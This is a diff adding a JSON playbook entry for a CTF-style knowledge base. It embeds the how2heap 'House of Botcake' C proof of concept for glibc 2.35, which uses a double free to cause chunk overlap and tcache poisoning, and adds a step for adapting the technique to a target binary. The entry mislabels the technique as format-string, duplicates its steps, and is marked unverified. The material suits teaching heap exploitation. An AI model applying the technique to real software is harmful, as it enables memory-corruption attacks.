@@ -1,0 +1,184 @@
+{
+  "id": "pwn-tech-how2heap-2146dc1430b9",
+  "technique_id": "TECH-EE02991EF1996546",
+  "name": "House of Botcake — how2heap glibc 2.35",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "format_string",
+  "platform": "how2heap glibc 2.35",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "glibc malloc",
+    "tcache",
+    "fastbin",
+    "unsorted bin",
+    "large bin"
+  ],
+  "description": "This attack should bypass the restriction introduced in https://sourceware.org/git/?p=glibc.git;a=commit;h=bcdaad21d4635931d1bd3b54a7894276925d081d If the libc does not include the restriction, you can simply double free the victim and do a simple tcache poisoning And thanks to @anton00b and @subwire for the weird name of this technique",
+  "concept": "This attack should bypass the restriction introduced in https://sourceware.org/git/?p=glibc.git;a=commit;h=bcdaad21d4635931d1bd3b54a7894276925d081d If the libc does not include the restriction, you can simply double free the victim and do a simple tcache poisoning And thanks to @anton00b and @subwire for the weird name of this technique",
+  "objective": "Understand and adapt the House Of Botcake — how2heap glibc 2.35 allocator technique.",
+  "prerequisites": [],
+  "indicators": [
+    "heap challenge",
+    "allocator metadata corruption",
+    "overlapping chunks",
+    "tcache/fastbin/unsorted bin manipulation"
+  ],
+  "flag_method": {},
+  "lessons_learned": [
+    "Technique: House Of Botcake — how2heap glibc 2.35.",
+    "The glibc version determines which checks and metadata layouts apply."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "shellphish/how2heap",
+    "url": "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/house_of_botcake.c",
+    "author": "shellphish",
+    "license": "see repository",
+    "path": "glibc_2.35/house_of_botcake.c",
+    "commit": "0205b88e1da730f582de259f59638b10da4956e7",
+    "source_urls": [
+      "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/house_of_botcake.c"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/house_of_botcake.c"
+  ],
+  "source_repository": "shellphish/how2heap",
+  "author": "shellphish",
+  "license": "see repository",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T17:29:54.972400+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+  "when": {
+    "signals": [
+      "heap",
+      "allocator",
+      "how2heap",
+      "pwn"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "This attack should bypass the restriction introduced in https://sourceware.org/git/?p=glibc.git;a=commit;h=bcdaad21d4635931d1bd3b54a7894276925d081d If the libc does not include the restriction, you can simply double free the victim and do a simple tcache poisoning And thanks to @anton00b and @subwire for the weird name of this technique",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo house_of_botcake.c && ./demo",
+      "code": "#include <stdio.h>\n#include <stdlib.h>\n#include <stdint.h>\n#include <string.h>\n#include <unistd.h>\n#include <assert.h>\n\n\nint main()\n{\n    /*\n     * This attack should bypass the restriction introduced in\n     * https://sourceware.org/git/?p=glibc.git;a=commit;h=bcdaad21d4635931d1bd3b54a7894276925d081d\n     * If the libc does not include the restriction, you can simply double free the victim and do a\n     * simple tcache poisoning\n     * And thanks to @anton00b and @subwire for the weird name of this technique */\n\n    // disable buffering so _IO_FILE does not interfere with our heap\n    setbuf(stdin, NULL);\n    setbuf(stdout, NULL);\n\n    // introduction\n    puts(\"This file demonstrates a powerful tcache poisoning attack by tricking malloc into\");\n    puts(\"returning a pointer to an arbitrary location (in this demo, the stack).\");\n    puts(\"This attack only relies on double free.\\n\");\n\n    // prepare the target\n    intptr_t stack_var[4];\n    puts(\"The address we want malloc() to return, namely,\");\n    printf(\"the target address is %p.\\n\\n\", stack_var);\n\n    // prepare heap layout\n    puts(\"Preparing heap layout\");\n    puts(\"Allocating 7 chunks(malloc(0x100)) for us to fill up tcache list later.\");\n    intptr_t *x[7];\n    for(int i=0; i<sizeof(x)/sizeof(intptr_t*); i++){\n        x[i] = malloc(0x100);\n    }\n    intptr_t *prev = malloc(0x100);\n    printf(\"Allocating a chunk for later consolidation: prev @ %p\\n\", prev);\n    intptr_t *a = malloc(0x100);\n    printf(\"Allocating the victim chunk: a @ %p\\n\", a);\n    puts(\"Allocating a padding to prevent consolidation.\\n\");\n    malloc(0x10);\n\n    // cause chunk overlapping\n    puts(\"Now we are able to cause chunk overlapping\");\n    puts(\"Step 1: fill up tcache list\");\n    for(int i=0; i<7; i++){\n        free(x[i]);\n    }\n    puts(\"Step 2: free the victim chunk so it will be added to unsorted bin\");\n    free(a);\n\n    puts(\"Step 3: free the previous chunk and make it consolidate with the victim chunk.\");\n    free(prev);\n\n    puts(\"Step 4: add the victim chunk to tcache list by taking one out from it and free victim again\\n\");\n    malloc(0x100);\n    /*VULNERABILITY*/\n    free(a);// a is already freed\n    /*VULNERABILITY*/\n\n    puts(\"Now we have the chunk overlapping primitive:\");\n    puts(\"This primitive will allow directly reading/writing objects, heap metadata, etc.\\n\");\n    puts(\"Below will use the chunk overlapping primitive to perform a tcache poisoning attack.\");\n\n    puts(\"Get the overlapping chunk from the unsorted bin.\");\n    intptr_t *unsorted = malloc(0x100 + 0x100 + 0x10);\n    puts(\"Use the overlapping chunk to control victim->next pointer.\");\n    // mangle the pointer since glibc 2.32\n    unsorted[0x110/sizeof(intptr_t)] = ((long)a >> 12) ^ (long)stack_var;\n\n    puts(\"Get back victim chunk from tcache. This will put target to tcache top.\");\n    a = malloc(0x100);\n    int a_size = a[-1] & 0xff0;\n    printf(\"victim @ %p, size: %#x, end @ %p\\n\", a, a_size, (void *)a+a_size);\n\n    puts(\"Get the target chunk from tcache.\");\n    intptr_t *target = malloc(0x100);\n    target[0] = 0xcafebabe;\n\n    printf(\"target @ %p == stack_var @ %p\\n\", target, stack_var);\n    assert(stack_var[0] == 0xcafebabe);\n    return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "This attack should bypass the restriction introduced in https://sourceware.org/git/?p=glibc.git;a=commit;h=bcdaad21d4635931d1bd3b54a7894276925d081d If the libc does not include the restriction, you can simply double free the victim and do a simple tcache poisoning And thanks to @anton00b and @subwire for the weird name of this technique",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo house_of_botcake.c && ./demo",
+      "code": "#include <stdio.h>\n#include <stdlib.h>\n#include <stdint.h>\n#include <string.h>\n#include <unistd.h>\n#include <assert.h>\n\n\nint main()\n{\n    /*\n     * This attack should bypass the restriction introduced in\n     * https://sourceware.org/git/?p=glibc.git;a=commit;h=bcdaad21d4635931d1bd3b54a7894276925d081d\n     * If the libc does not include the restriction, you can simply double free the victim and do a\n     * simple tcache poisoning\n     * And thanks to @anton00b and @subwire for the weird name of this technique */\n\n    // disable buffering so _IO_FILE does not interfere with our heap\n    setbuf(stdin, NULL);\n    setbuf(stdout, NULL);\n\n    // introduction\n    puts(\"This file demonstrates a powerful tcache poisoning attack by tricking malloc into\");\n    puts(\"returning a pointer to an arbitrary location (in this demo, the stack).\");\n    puts(\"This attack only relies on double free.\\n\");\n\n    // prepare the target\n    intptr_t stack_var[4];\n    puts(\"The address we want malloc() to return, namely,\");\n    printf(\"the target address is %p.\\n\\n\", stack_var);\n\n    // prepare heap layout\n    puts(\"Preparing heap layout\");\n    puts(\"Allocating 7 chunks(malloc(0x100)) for us to fill up tcache list later.\");\n    intptr_t *x[7];\n    for(int i=0; i<sizeof(x)/sizeof(intptr_t*); i++){\n        x[i] = malloc(0x100);\n    }\n    intptr_t *prev = malloc(0x100);\n    printf(\"Allocating a chunk for later consolidation: prev @ %p\\n\", prev);\n    intptr_t *a = malloc(0x100);\n    printf(\"Allocating the victim chunk: a @ %p\\n\", a);\n    puts(\"Allocating a padding to prevent consolidation.\\n\");\n    malloc(0x10);\n\n    // cause chunk overlapping\n    puts(\"Now we are able to cause chunk overlapping\");\n    puts(\"Step 1: fill up tcache list\");\n    for(int i=0; i<7; i++){\n        free(x[i]);\n    }\n    puts(\"Step 2: free the victim chunk so it will be added to unsorted bin\");\n    free(a);\n\n    puts(\"Step 3: free the previous chunk and make it consolidate with the victim chunk.\");\n    free(prev);\n\n    puts(\"Step 4: add the victim chunk to tcache list by taking one out from it and free victim again\\n\");\n    malloc(0x100);\n    /*VULNERABILITY*/\n    free(a);// a is already freed\n    /*VULNERABILITY*/\n\n    puts(\"Now we have the chunk overlapping primitive:\");\n    puts(\"This primitive will allow directly reading/writing objects, heap metadata, etc.\\n\");\n    puts(\"Below will use the chunk overlapping primitive to perform a tcache poisoning attack.\");\n\n    puts(\"Get the overlapping chunk from the unsorted bin.\");\n    intptr_t *unsorted = malloc(0x100 + 0x100 + 0x10);\n    puts(\"Use the overlapping chunk to control victim->next pointer.\");\n    // mangle the pointer since glibc 2.32\n    unsorted[0x110/sizeof(intptr_t)] = ((long)a >> 12) ^ (long)stack_var;\n\n    puts(\"Get back victim chunk from tcache. This will put target to tcache top.\");\n    a = malloc(0x100);\n    int a_size = a[-1] & 0xff0;\n    printf(\"victim @ %p, size: %#x, end @ %p\\n\", a, a_size, (void *)a+a_size);\n\n    puts(\"Get the target chunk from tcache.\");\n    intptr_t *target = malloc(0x100);\n    target[0] = 0xcafebabe;\n\n    printf(\"target @ %p == stack_var @ %p\\n\", target, stack_var);\n    assert(stack_var[0] == 0xcafebabe);\n    return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "gdb",
+    "pwndbg",
+    "gef",
+    "pwntools",
+    "glibc"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T17:29:54.972460+00:00",
+  "updated_at": "2026-11-27T17:38:39.144448+00:00"
+}
